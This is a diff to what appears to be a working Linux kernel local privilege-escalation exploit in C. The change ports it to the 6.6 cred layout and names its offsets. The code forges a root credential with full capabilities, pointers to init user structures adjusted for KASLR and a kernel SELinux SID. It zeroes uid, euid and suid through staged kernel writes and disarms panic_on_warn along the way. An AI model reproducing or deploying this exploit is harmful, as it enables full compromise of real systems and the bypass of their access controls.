@@ -2159,12 +2159,14 @@ static void run_plant(unsigned long long target, int tag, int mode,
              * WARN_ON_ONCE(RB_EMPTY_NODE) in timerqueue_del; calling it is
              * safe because the fake path pre-zeroes panic_on_warn.
              *
-             * After the erase (6.1 cred layout):
-             *   +0x00 usage|uid = parent color A (uid is dirty)
-             *   +0x08 gid|suid  = target, written by __rb_change_child
-             *   +0x10 sgid|euid = rb_left (target)
-             * uid and euid are repaired by later zero plants; suid/sgid
-             * keep the target value, which is harmless for the exec.
+             * After the erase (6.6 cred layout):
+             *   +0x00 usage     = parent color A (nonzero)
+             *   +0x08 uid|gid   = target, written by __rb_change_child
+             *   +0x10 suid|sgid = rb_left (target)
+             *   +0x18 euid|egid = zero from the payload
+             * uid/gid and euid/egid are repaired by later zero plants;
+             * suid/sgid are zeroed too, so no forged process carries a
+             * junk id.
              */
             size_t blob = 0, cand[] = {0x1f00, 0x1000, 0x1800, 0x800,
                                        0x100, 0x0};
@@ -2208,19 +2210,19 @@ static void run_plant(unsigned long long target, int tag, int mode,
                 build_payload(payload, off, V + 0x78, target);
                 /* The node fields at +0x00 and +0x10 are already set; fill
                  * in the rest of the fake cred around them. */
-                *(unsigned long long *)(pc + 0x28) = FULLCAP; /* inherit */
-                *(unsigned long long *)(pc + 0x30) = FULLCAP; /* permitted */
-                *(unsigned long long *)(pc + 0x38) = FULLCAP; /* effective */
-                *(unsigned long long *)(pc + 0x40) = FULLCAP; /* bset */
-                *(unsigned long long *)(pc + 0x48) = FULLCAP; /* ambient */
-                *(unsigned long long *)(pc + 0x78) = page + blob;
-                *(unsigned long long *)(pc + 0x80) =
+                *(unsigned long long *)(pc + CRED_CAP_INH_OFF) = FULLCAP;
+                *(unsigned long long *)(pc + CRED_CAP_PRM_OFF) = FULLCAP;
+                *(unsigned long long *)(pc + CRED_CAP_EFF_OFF) = FULLCAP;
+                *(unsigned long long *)(pc + CRED_CAP_BSET_OFF) = FULLCAP;
+                *(unsigned long long *)(pc + CRED_CAP_AMB_OFF) = FULLCAP;
+                *(unsigned long long *)(pc + CRED_SECURITY_OFF) = page + blob;
+                *(unsigned long long *)(pc + CRED_USER_OFF) =
                     ROOT_USER_STATIC + g_slide;
-                *(unsigned long long *)(pc + 0x88) =
+                *(unsigned long long *)(pc + CRED_USER_NS_OFF) =
                     INIT_USER_NS_STATIC + g_slide;
-                *(unsigned long long *)(pc + 0x90) =
+                *(unsigned long long *)(pc + CRED_UCOUNTS_OFF) =
                     INIT_UCOUNTS_STATIC + g_slide;
-                *(unsigned long long *)(pc + 0x98) =
+                *(unsigned long long *)(pc + CRED_GROUP_INFO_OFF) =
                     INIT_GROUPS_STATIC + g_slide;
                 *(unsigned int *)(payload + blob + SELINUX_BLOB_OFF) =
                     SELINUX_SID_KERNEL;                    /* osid */
@@ -4073,14 +4075,14 @@ int main(int argc, char **argv)
          */
         if (stage_write(fc.A + CRED_UID_OFF, 0, "fake_uid", raw, NULL, 0))
             park_forever("fake uid fix failed");
-        if (stage_write(fc.A + 0x14, 0, "fake_euid", raw, NULL, 0))
+        if (stage_write(fc.A + CRED_EUID_OFF, 0, "fake_euid", raw, NULL, 0))
             park_forever("fake euid fix failed");
         /*
-         * suid/sgid sit at +0xC and land on the node's target field
-         * (sgid = garbage low bits of &task->cred).  Zero them too so no
-         * forged-cred process ever carries a junk gid anywhere.
+         * suid/sgid sit at +0x10 and land on the node's rb_left field
+         * (dirty target bits).  Zero them too so no forged-cred process
+         * ever carries a junk id anywhere.
          */
-        if (stage_write(fc.A + 0xC, 0, "fake_suid", raw, NULL, 0))
+        if (stage_write(fc.A + CRED_SUID_OFF, 0, "fake_suid", raw, NULL, 0))
             park_forever("fake suid fix failed");
     }
     logf("[+] cred writes landed, waking child\n");
